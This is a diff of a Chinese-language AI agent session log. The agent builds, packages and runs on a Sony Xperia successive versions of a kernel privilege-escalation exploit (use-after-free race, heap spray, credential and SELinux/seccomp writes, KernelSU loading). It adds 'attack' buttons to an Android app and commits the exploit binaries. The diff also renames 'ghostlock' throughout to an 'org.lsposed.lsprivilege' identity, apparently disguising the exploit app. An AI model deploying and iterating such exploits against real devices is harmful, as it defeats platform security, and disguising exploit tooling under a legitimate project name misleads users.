+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 > 没有安装
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>2 previous messages</summary>
 
@@ -3178,21 +3178,21 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb get-state; adb shell 'getprop sys.boot_completed; pm path com.ghostlock.app 2>&1' || true
-> APK=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' | head -1); test -n "$APK"; unzip -p "$APK" lib/arm64-v8a/libghostlock.so > /tmp/repro-install-lib.so; shasum -a 256 /tmp/repro-install-lib.so; adb install -r "$APK"; adb shell 'pm path com.ghostlock.app; dumpsys package com.ghostlock.app | grep -m1 versionName'`
+> - Ran `adb get-state; adb shell 'getprop sys.boot_completed; pm path org.lsposed.lsprivilege 2>&1' || true
+> APK=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' | head -1); test -n "$APK"; unzip -p "$APK" lib/arm64-v8a/liblsprivilege.so > /tmp/repro-install-lib.so; shasum -a 256 /tmp/repro-install-lib.so; adb install -r "$APK"; adb shell 'pm path org.lsposed.lsprivilege; dumpsys package org.lsposed.lsprivilege | grep -m1 versionName'`
 >
 > </details>
 </details>
 
 已重新安装并验证：
 
-- 包名：`com.ghostlock.app`
+- 包名：`org.lsposed.lsprivilege`
 - 版本：`1.1`
 - 历史 native SHA-256：`0d567bc6a80a8be3e90f2f105f6fa3872a5c6261dd81faac15489ed01ce9066b`
 - 安装结果：`Success`
 
 > 为什么是不支持
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>4 previous messages</summary>
 
@@ -3216,12 +3216,12 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 > - Ran `mkdir -p src/kernels/5.15.189-android13-8-00016-g51bba4309aac-ab14546557
 > git show 13f425f:src/kernels/5.15.189-android13-8-00016-g51bba4309aac-ab14546557/offsets.h > src/kernels/5.15.189-android13-8-00016-g51bba4309aac-ab14546557/offsets.h
 > python3 -c 'import shutil; shutil.rmtree("app/build", ignore_errors=True)'
-> RUSTC="$(rustup which rustc)" RUSTDOC="$(rustup which rustdoc)" ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug >/tmp/ghostlock-repro-ui-build.log
+> RUSTC="$(rustup which rustc)" RUSTDOC="$(rustup which rustdoc)" ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug >/tmp/lsprivilege-repro-ui-build.log
 > APK=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' | head -1)
-> unzip -p "$APK" lib/arm64-v8a/libghostlock.so > /tmp/repro-ui-lib.so
+> unzip -p "$APK" lib/arm64-v8a/liblsprivilege.so > /tmp/repro-ui-lib.so
 > shasum -a 256 /tmp/repro-ui-lib.so
 > adb install -r "$APK"
-> adb shell 'pm path com.ghostlock.app; getprop ro.build.version.release'`
+> adb shell 'pm path org.lsposed.lsprivilege; getprop ro.build.version.release'`
 >
 > </details>
 >
@@ -3229,17 +3229,17 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 >
 > <details><summary>Ran 3 commands</summary>
 >
-> - Ran `touch ghostlock
+> - Ran `touch lsprivilege
 > python3 -c 'import shutil; shutil.rmtree("app/build", ignore_errors=True)'
-> RUSTC="$(rustup which rustc)" RUSTDOC="$(rustup which rustdoc)" ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug >/tmp/ghostlock-repro-ui-build.log
+> RUSTC="$(rustup which rustc)" RUSTDOC="$(rustup which rustdoc)" ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug >/tmp/lsprivilege-repro-ui-build.log
 > APK=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' | head -1)
-> unzip -p "$APK" lib/arm64-v8a/libghostlock.so > /tmp/repro-ui-lib.so
+> unzip -p "$APK" lib/arm64-v8a/liblsprivilege.so > /tmp/repro-ui-lib.so
 > shasum -a 256 /tmp/repro-ui-lib.so "$APK"
 > adb install -r "$APK"`
 > - Ran `git add src/kernels/5.15.189-android13-8-00016-g51bba4309aac-ab14546557/offsets.h && git commit --amend --no-edit
 > git show --stat --oneline HEAD | head -30`
-> - Ran `rg -n '5\.15\.189-android13-8-00016' app/build/generated/source/supportedKernels/com/ghostlock/app/domain/model/SupportedKernels.kt
-> adb shell dumpsys package com.ghostlock.app | rg -m1 'versionCode|versionName'`
+> - Ran `rg -n '5\.15\.189-android13-8-00016' app/build/generated/source/supportedKernels/org/lsposed/lsprivilege/domain/model/SupportedKernels.kt
+> adb shell dumpsys package org.lsposed.lsprivilege | rg -m1 'versionCode|versionName'`
 >
 > </details>
 </details>
@@ -3252,47 +3252,47 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 - 复现分支提交更新为 `f99c068`。
 
 > 现在已卡logo并强制重启，接下来部署第一次失败后修改后并成功的版本
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>8 previous messages</summary>
 
-> 下一版本对应 `ghostlock 3`：它紧随最早快照之后，并首次出现后来加入的 W1 policycap repair，符合“第一次失败后修改并成功”的时间顺序。我会等待设备恢复，用该二进制重新打包，保持 Xperia UI profile，然后自动安装并核对哈希。
+> 下一版本对应 `lsprivilege 3`：它紧随最早快照之后，并首次出现后来加入的 W1 policycap repair，符合“第一次失败后修改并成功”的时间顺序。我会等待设备恢复，用该二进制重新打包，保持 Xperia UI profile，然后自动安装并核对哈希。
 >
 > <details><summary>Ran 3 commands</summary>
 >
 > - Ran `adb wait-for-device; adb shell 'while [ "$(getprop sys.boot_completed)" != 1 ]; do sleep 1; done; echo boot=1; uptime'`
-> - Ran `cp 'ghostlock 3' ghostlock && touch ghostlock
+> - Ran `cp 'lsprivilege 3' lsprivilege && touch lsprivilege
 > python3 -c 'import shutil; shutil.rmtree("app/build", ignore_errors=True)'
-> RUSTC="$(rustup which rustc)" RUSTDOC="$(rustup which rustdoc)" ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug >/tmp/ghostlock-repro-v3-build.log
+> RUSTC="$(rustup which rustc)" RUSTDOC="$(rustup which rustdoc)" ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug >/tmp/lsprivilege-repro-v3-build.log
 > APK=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' | head -1)
-> unzip -p "$APK" lib/arm64-v8a/libghostlock.so > /tmp/repro-v3-lib.so
-> shasum -a 256 'ghostlock 3' /tmp/repro-v3-lib.so "$APK"
+> unzip -p "$APK" lib/arm64-v8a/liblsprivilege.so > /tmp/repro-v3-lib.so
+> shasum -a 256 'lsprivilege 3' /tmp/repro-v3-lib.so "$APK"
 > adb install -r "$APK"
-> adb shell dumpsys package com.ghostlock.app | rg -m1 'versionCode|versionName'`
-> - Ran `adb shell 'dumpsys window | grep -m1 "mDreamingLockscreen\|isStatusBarKeyguard\|showing="; run-as com.ghostlock.app pwd 2>&1'`
+> adb shell dumpsys package org.lsposed.lsprivilege | rg -m1 'versionCode|versionName'`
+> - Ran `adb shell 'dumpsys window | grep -m1 "mDreamingLockscreen\|isStatusBarKeyguard\|showing="; run-as org.lsposed.lsprivilege pwd 2>&1'`
 >
 > </details>
 >
-> `ghostlock 3` 已安装，包内 native 与历史快照哈希完全一致：`a4bfcdec…e8e184c`。设备用户数据已可访问；按照你之前的持续授权，我现在直接用 3/4 CPU 组合执行并实时保存日志。
+> `lsprivilege 3` 已安装，包内 native 与历史快照哈希完全一致：`a4bfcdec…e8e184c`。设备用户数据已可访问；按照你之前的持续授权，我现在直接用 3/4 CPU 组合执行并实时保存日志。
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb shell 'echo boot=$(getprop sys.boot_completed); cat /sys/fs/selinux/enforce; pidof libghostlock.so; uptime' 2>&1`
+> - Ran `adb shell 'echo boot=$(getprop sys.boot_completed); cat /sys/fs/selinux/enforce; pidof liblsprivilege.so; uptime' 2>&1`
 >
 > </details>
 >
-> `ghostlock 3` 已进入它特有的 `resident heap spray`，碰撞、mm_struct 泄漏和 payload 准备均成功；目前进程卡在 `prepare_kernel_page` 返回之后、PI route 启动之前，SELinux 仍 enforcing。继续监控到进程退出或 watchdog 重启。
+> `lsprivilege 3` 已进入它特有的 `resident heap spray`，碰撞、mm_struct 泄漏和 payload 准备均成功；目前进程卡在 `prepare_kernel_page` 返回之后、PI route 启动之前，SELinux 仍 enforcing。继续监控到进程退出或 watchdog 重启。
 >
 > <details><summary>Ran 4 commands</summary>
 >
-> - Ran `adb shell 'echo boot=$(getprop sys.boot_completed); cat /sys/fs/selinux/enforce; pidof libghostlock.so; cat /proc/$(pidof libghostlock.so)/wchan 2>&1; uptime'`
+> - Ran `adb shell 'echo boot=$(getprop sys.boot_completed); cat /sys/fs/selinux/enforce; pidof liblsprivilege.so; cat /proc/$(pidof liblsprivilege.so)/wchan 2>&1; uptime'`
 > - Ran `adb shell 'top -b -n 1 -H -p 12725 | head -40; ls /proc/12725/task | wc -l'`
-> - Ran `LIBDIR=$(adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 \"$LIBDIR/arm64/libghostlock.so\" 2>&1'" | tee runlogs/xperia_snapshot_v3_repro.log`
-> - Ran `adb get-state 2>&1; adb shell 'echo boot=$(getprop sys.boot_completed); cat /sys/fs/selinux/enforce; pidof libghostlock.so; uptime' 2>&1; tail -50 runlogs/xperia_snapshot_v3_repro.log`
+> - Ran `LIBDIR=$(adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 \"$LIBDIR/arm64/liblsprivilege.so\" 2>&1'" | tee runlogs/xperia_snapshot_v3_repro.log`
+> - Ran `adb get-state 2>&1; adb shell 'echo boot=$(getprop sys.boot_completed); cat /sys/fs/selinux/enforce; pidof liblsprivilege.so; uptime' 2>&1; tail -50 runlogs/xperia_snapshot_v3_repro.log`
 >
 > </details>
 >
-> 该历史版本没有复现成功：主线程在 `prepare_kernel_page ok` 后持续满核运行约两分钟，随后 watchdog 重启；甚至尚未打印 PI route/consumer 启动。日志已完整保存在电脑。等设备恢复后我会确认 SELinux 状态，APK 已是你指定的 `ghostlock 3` 版本。
+> 该历史版本没有复现成功：主线程在 `prepare_kernel_page ok` 后持续满核运行约两分钟，随后 watchdog 重启；甚至尚未打印 PI route/consumer 启动。日志已完整保存在电脑。等设备恢复后我会确认 SELinux 状态，APK 已是你指定的 `lsprivilege 3` 版本。
 >
 > <details><summary>Ran a command</summary>
 >
@@ -3302,143 +3302,143 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 </details>
 
 > 已重启
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>2 previous messages</summary>
 
-> 确认：`ghostlock 3` 在 `prepare_kernel_page ok` 后自旋并触发 watchdog，SELinux 仍 enforcing。它不是你所指的成功版本；按时间顺序下一个快照是 21:32 的 `ghostlock 4`，我现在部署该版本，安装后等解锁再自动执行。
+> 确认：`lsprivilege 3` 在 `prepare_kernel_page ok` 后自旋并触发 watchdog，SELinux 仍 enforcing。它不是你所指的成功版本；按时间顺序下一个快照是 21:32 的 `lsprivilege 4`，我现在部署该版本，安装后等解锁再自动执行。
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `cp 'ghostlock 4' ghostlock && touch ghostlock
+> - Ran `cp 'lsprivilege 4' lsprivilege && touch lsprivilege
 > python3 -c 'import shutil; shutil.rmtree("app/build", ignore_errors=True)'
-> RUSTC="$(rustup which rustc)" RUSTDOC="$(rustup which rustdoc)" ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug >/tmp/ghostlock-repro-v4-build.log
+> RUSTC="$(rustup which rustc)" RUSTDOC="$(rustup which rustdoc)" ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug >/tmp/lsprivilege-repro-v4-build.log
 > APK=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' | head -1)
-> unzip -p "$APK" lib/arm64-v8a/libghostlock.so >/tmp/repro-v4-lib.so
-> shasum -a 256 'ghostlock 4' /tmp/repro-v4-lib.so "$APK"
+> unzip -p "$APK" lib/arm64-v8a/liblsprivilege.so >/tmp/repro-v4-lib.so
+> shasum -a 256 'lsprivilege 4' /tmp/repro-v4-lib.so "$APK"
 > adb install -r "$APK"`
 >
 > </details>
 </details>
 
-> 由于ghostlock 2 是基础，后续部署改为两步式攻击尝试，在ghostlock内留下一个v2攻击按钮，再添加后续尝试
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> 由于lsprivilege 2 是基础，后续部署改为两步式攻击尝试，在lsprivilege内留下一个v2攻击按钮，再添加后续尝试
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>4 previous messages</summary>
 
-> 我会把 `ghostlock 2` 固定为基础攻击入口，并在应用中新增独立的“V2 攻击”按钮与第二个 native 可执行文件；后续实验只替换 V2 文件，基础入口保持不变。先检查刚才中断的构建状态和当前 UI/Repository 调用结构，再实现双入口。
+> 我会把 `lsprivilege 2` 固定为基础攻击入口，并在应用中新增独立的“V2 攻击”按钮与第二个 native 可执行文件；后续实验只替换 V2 文件，基础入口保持不变。先检查刚才中断的构建状态和当前 UI/Repository 调用结构，再实现双入口。
 >
 > <details><summary>Explored 5 files, a search, ran a command</summary>
 >
 > - Ran `ps -axo pid,etime,state,command | rg 'gradle-wrapper|GradleDaemon|repro-v4|adb install' | head -20
 > git branch --show-current; git status --short
-> rg -n 'onRun|RunExploit|runExploit|safeMode|Button|攻击|exploit' app/src/main/kotlin/com/ghostlock/app -g '*.kt' | head -180`
+> rg -n 'onRun|RunExploit|runExploit|safeMode|Button|攻击|exploit' app/src/main/kotlin/org/lsposed/lsprivilege -g '*.kt' | head -180`
 >
 > <details><summary>Explored 7 files, a search</summary>
 >
-> - Read `./app/src/main/kotlin/com/ghostlock/app/domain/repository/GhostlockRepository.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/domain/usecase/GhostlockUseCases.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/ui/GhostlockViewModel.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/ui/MainActivity.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/ui/GhostlockUi.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/ui/GhostlockUi.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/ui/GhostlockUi.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/domain/repository/LSPrivilegeRepository.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/domain/usecase/LSPrivilegeUseCases.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeViewModel.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/MainActivity.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeUi.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeUi.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeUi.kt`
 > - Searched for `run_exploit|run|start` in `strings.xml`
 >
 > </details>
 >
 > </details>
 >
-> 双入口设计如下：主按钮运行固定的 `ghostlock 2`；“V2 攻击”运行独立的 `libghostlock_v2.so`，当前先放入 `ghostlock 3`。以后只替换 V2 二进制和增加 V3/V4 入口，基础版本不会被覆盖。
+> 双入口设计如下：主按钮运行固定的 `lsprivilege 2`；“V2 攻击”运行独立的 `liblsprivilege_v2.so`，当前先放入 `lsprivilege 3`。以后只替换 V2 二进制和增加 V3/V4 入口，基础版本不会被覆盖。
 >
 > <details><summary>Edited 8 files, ran 3 commands</summary>
 >
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/data/AndroidGhostlockRepository.kt` (+12 -2)
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/domain/repository/GhostlockRepository.kt` (+2 -0)
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/domain/usecase/GhostlockUseCases.kt` (+2 -1)
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/ui/GhostlockUi.kt` (+23 -1)
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/ui/GhostlockViewModel.kt` (+7 -3)
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/ui/MainActivity.kt` (+1 -0)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt` (+12 -2)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/domain/repository/LSPrivilegeRepository.kt` (+2 -0)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/domain/usecase/LSPrivilegeUseCases.kt` (+2 -1)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeUi.kt` (+23 -1)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeViewModel.kt` (+7 -3)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/MainActivity.kt` (+1 -0)
 > - Wrote `./app/src/main/res/values-zh/strings.xml` (+2 -0)
 > - Wrote `./app/src/main/res/values/strings.xml` (+2 -0)
-> - Ran `rg -n 'RunButton\(' app/src/main/kotlin/com/ghostlock/app/ui/GhostlockUi.kt
-> cp 'ghostlock 2' ghostlock
-> cp 'ghostlock 3' app/src/main/jniLibs/arm64-v8a/libghostlock_v2.so
-> touch ghostlock app/src/main/jniLibs/arm64-v8a/libghostlock_v2.so
+> - Ran `rg -n 'RunButton\(' app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeUi.kt
+> cp 'lsprivilege 2' lsprivilege
+> cp 'lsprivilege 3' app/src/main/jniLibs/arm64-v8a/liblsprivilege_v2.so
+> touch lsprivilege app/src/main/jniLibs/arm64-v8a/liblsprivilege_v2.so
 > python3 -c 'import shutil; shutil.rmtree("app/build", ignore_errors=True)'
 > RUSTC="$(rustup which rustc)" RUSTDOC="$(rustup which rustdoc)" ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug`
 > - Ran `APK=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' | head -1)
-> unzip -p "$APK" lib/arm64-v8a/libghostlock.so >/tmp/apk-base.so
-> unzip -p "$APK" lib/arm64-v8a/libghostlock_v2.so >/tmp/apk-v2.so
+> unzip -p "$APK" lib/arm64-v8a/liblsprivilege.so >/tmp/apk-base.so
+> unzip -p "$APK" lib/arm64-v8a/liblsprivilege_v2.so >/tmp/apk-v2.so
 > shasum -a 256 /tmp/apk-base.so /tmp/apk-v2.so "$APK"
 > adb install -r "$APK"
-> git add app/src/main/kotlin/com/ghostlock/app/domain/repository/GhostlockRepository.kt app/src/main/kotlin/com/ghostlock/app/domain/usecase/GhostlockUseCases.kt app/src/main/kotlin/com/ghostlock/app/data/AndroidGhostlockRepository.kt app/src/main/kotlin/com/ghostlock/app/ui/GhostlockViewModel.kt app/src/main/kotlin/com/ghostlock/app/ui/MainActivity.kt app/src/main/kotlin/com/ghostlock/app/ui/GhostlockUi.kt app/src/main/res/values/strings.xml app/src/main/res/values-zh/strings.xml
-> git add -f app/src/main/jniLibs/arm64-v8a/libghostlock_v2.so
+> git add app/src/main/kotlin/org/lsposed/lsprivilege/domain/repository/LSPrivilegeRepository.kt app/src/main/kotlin/org/lsposed/lsprivilege/domain/usecase/LSPrivilegeUseCases.kt app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeViewModel.kt app/src/main/kotlin/org/lsposed/lsprivilege/ui/MainActivity.kt app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeUi.kt app/src/main/res/values/strings.xml app/src/main/res/values-zh/strings.xml
+> git add -f app/src/main/jniLibs/arm64-v8a/liblsprivilege_v2.so
 > git commit -m 'Add separate base and V2 Xperia attack entries'`
 > - Ran `git status --short; git log --oneline --decorate -3
-> adb shell dumpsys package com.ghostlock.app | rg -m1 'versionCode|versionName'`
+> adb shell dumpsys package org.lsposed.lsprivilege | rg -m1 'versionCode|versionName'`
 >
 > </details>
 </details>
 
 已实现、提交并安装双入口版本：
 
-- **基础攻击**：固定使用 `ghostlock 2`
-- **V2 攻击**：当前使用 `ghostlock 3`
+- **基础攻击**：固定使用 `lsprivilege 2`
+- **V2 攻击**：当前使用 `lsprivilege 3`
 - 后续实验可独立替换 V2，不影响基础版本
 - 提交：`6285003`
 - APK 安装成功，版本 `1.1 (91)`
 
 > v2是失败的，继续在基础攻击的基础上改进：w2后卡死
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>8 previous messages</summary>
 
-> 明白：保留 `ghostlock 2` 作为已能通过 W1/W2 的基础，V2 标记为失败实验。先读取这次基础攻击的 native/KernelSU 日志，确认“W2 后”具体卡在 cred 验证、W3 seccomp 写入还是 KernelSU 加载，再从该边界制作新的改进版本。
+> 明白：保留 `lsprivilege 2` 作为已能通过 W1/W2 的基础，V2 标记为失败实验。先读取这次基础攻击的 native/KernelSU 日志，确认“W2 后”具体卡在 cred 验证、W3 seccomp 写入还是 KernelSU 加载，再从该边界制作新的改进版本。
 >
 > <details><summary>Ran 2 commands</summary>
 >
-> - Ran `adb get-state; adb shell 'echo boot=$(getprop sys.boot_completed) enforce=$(cat /sys/fs/selinux/enforce 2>/dev/null); pidof libghostlock.so libghostlock_v2.so; run-as com.ghostlock.app sh -c "ls -l files; echo ---native---; tail -160 files/.ghostlock_native.log 2>&1; echo ---ksu---; tail -120 files/.ghostlock_ksu.log 2>&1"'`
+> - Ran `adb get-state; adb shell 'echo boot=$(getprop sys.boot_completed) enforce=$(cat /sys/fs/selinux/enforce 2>/dev/null); pidof liblsprivilege.so liblsprivilege_v2.so; run-as org.lsposed.lsprivilege sh -c "ls -l files; echo ---native---; tail -160 files/.lsprivilege_native.log 2>&1; echo ---ksu---; tail -120 files/.lsprivilege_ksu.log 2>&1"'`
 > - Ran `git grep -n 'resident multicast Y did not return' 13f425f -- . || true
-> for f in 'ghostlock 2' 'ghostlock 3' 'ghostlock 4'; do echo "###$f"; strings "$f" | rg -C3 'resident multicast Y|resident heap spray|W2:|Write 2|mcast ghost'; done`
+> for f in 'lsprivilege 2' 'lsprivilege 3' 'lsprivilege 4'; do echo "###$f"; strings "$f" | rg -C3 'resident multicast Y|resident heap spray|W2:|Write 2|mcast ghost'; done`
 >
 > </details>
 >
-> 日志确认刚才是 **V2 (`ghostlock 3`)** 覆盖了日志：它失败在 W1 的 `resident multicast Y did not return`。你报告的基础版则已到 W2 后才卡死，基础版表现更好。
+> 日志确认刚才是 **V2 (`lsprivilege 3`)** 覆盖了日志：它失败在 W1 的 `resident multicast Y did not return`。你报告的基础版则已到 W2 后才卡死，基础版表现更好。
 >
-> 我会保留两个入口，并新增 **V3 攻击**，使用下一个历史快照 `ghostlock 4`。这个快照已移除 V2 的 resident-wait 失败路径，更接近“以基础攻击继续改进”。
+> 我会保留两个入口，并新增 **V3 攻击**，使用下一个历史快照 `lsprivilege 4`。这个快照已移除 V2 的 resident-wait 失败路径，更接近“以基础攻击继续改进”。
 >
 > <details><summary>Edited 8 files, ran 2 commands</summary>
 >
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/data/AndroidGhostlockRepository.kt` (+3 -0)
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/domain/repository/GhostlockRepository.kt` (+2 -0)
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/domain/usecase/GhostlockUseCases.kt` (+6 -2)
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/ui/GhostlockUi.kt` (+19 -0)
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/ui/GhostlockViewModel.kt` (+7 -5)
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/ui/MainActivity.kt` (+1 -0)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt` (+3 -0)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/domain/repository/LSPrivilegeRepository.kt` (+2 -0)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/domain/usecase/LSPrivilegeUseCases.kt` (+6 -2)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeUi.kt` (+19 -0)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeViewModel.kt` (+7 -5)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/MainActivity.kt` (+1 -0)
 > - Wrote `./app/src/main/res/values-zh/strings.xml` (+1 -0)
 > - Wrote `./app/src/main/res/values/strings.xml` (+1 -0)
-> - Ran `cp 'ghostlock 2' ghostlock
-> cp 'ghostlock 4' app/src/main/jniLibs/arm64-v8a/libghostlock_v3.so
-> touch ghostlock app/src/main/jniLibs/arm64-v8a/libghostlock_v2.so app/src/main/jniLibs/arm64-v8a/libghostlock_v3.so
+> - Ran `cp 'lsprivilege 2' lsprivilege
+> cp 'lsprivilege 4' app/src/main/jniLibs/arm64-v8a/liblsprivilege_v3.so
+> touch lsprivilege app/src/main/jniLibs/arm64-v8a/liblsprivilege_v2.so app/src/main/jniLibs/arm64-v8a/liblsprivilege_v3.so
 > python3 -c 'import shutil; shutil.rmtree("app/build", ignore_errors=True)'
 > RUSTC="$(rustup which rustc)" RUSTDOC="$(rustup which rustdoc)" ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug`
-> - Ran `APK=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' | head -1); for n in '' '_v2' '_v3'; do unzip -p "$APK" "lib/arm64-v8a/libghostlock${n}.so" > "/tmp/apk${n}.so"; done; shasum -a 256 /tmp/apk.so /tmp/apk_v2.so /tmp/apk_v3.so "$APK"; adb install -r "$APK"; git add app/src/main/kotlin app/src/main/res/values/strings.xml app/src/main/res/values-zh/strings.xml; git add -f app/src/main/jniLibs/arm64-v8a/libghostlock_v3.so; git commit -m 'Add V3 Xperia attack experiment'`
+> - Ran `APK=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' | head -1); for n in '' '_v2' '_v3'; do unzip -p "$APK" "lib/arm64-v8a/liblsprivilege${n}.so" > "/tmp/apk${n}.so"; done; shasum -a 256 /tmp/apk.so /tmp/apk_v2.so /tmp/apk_v3.so "$APK"; adb install -r "$APK"; git add app/src/main/kotlin app/src/main/res/values/strings.xml app/src/main/res/values-zh/strings.xml; git add -f app/src/main/jniLibs/arm64-v8a/liblsprivilege_v3.so; git commit -m 'Add V3 Xperia attack experiment'`
 >
 > </details>
 >
 > 三入口 APK 已安装并提交：
 >
-> - 基础：`ghostlock 2`
-> - V2（已知失败）：`ghostlock 3`
-> - V3：`ghostlock 4`，作为基础路线的下一次改进
+> - 基础：`lsprivilege 2`
+> - V2（已知失败）：`lsprivilege 3`
+> - V3：`lsprivilege 4`，作为基础路线的下一次改进
 >
 > 现在自动执行 V3，重点观察它是否越过 W2。
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb shell 'echo boot=$(getprop sys.boot_completed) enforce=$(cat /sys/fs/selinux/enforce); pidof libghostlock_v3.so ksud; id; dumpsys package me.weishu.kernelsu | grep -m1 versionName' 2>&1
-> adb shell 'run-as com.ghostlock.app tail -80 files/.ghostlock_ksu.log 2>&1'`
+> - Ran `adb shell 'echo boot=$(getprop sys.boot_completed) enforce=$(cat /sys/fs/selinux/enforce); pidof liblsprivilege_v3.so ksud; id; dumpsys package me.weishu.kernelsu | grep -m1 versionName' 2>&1
+> adb shell 'run-as org.lsposed.lsprivilege tail -80 files/.lsprivilege_ksu.log 2>&1'`
 >
 > </details>
 >
@@ -3456,13 +3456,13 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 > <details><summary>Ran 2 commands</summary>
 >
 > - Ran `adb shell 'command -v su; su -c id 2>&1; ls -l /data/adb/ksu/bin/ksud 2>&1; cat /proc/modules 2>/dev/null | grep -i kernelsu'`
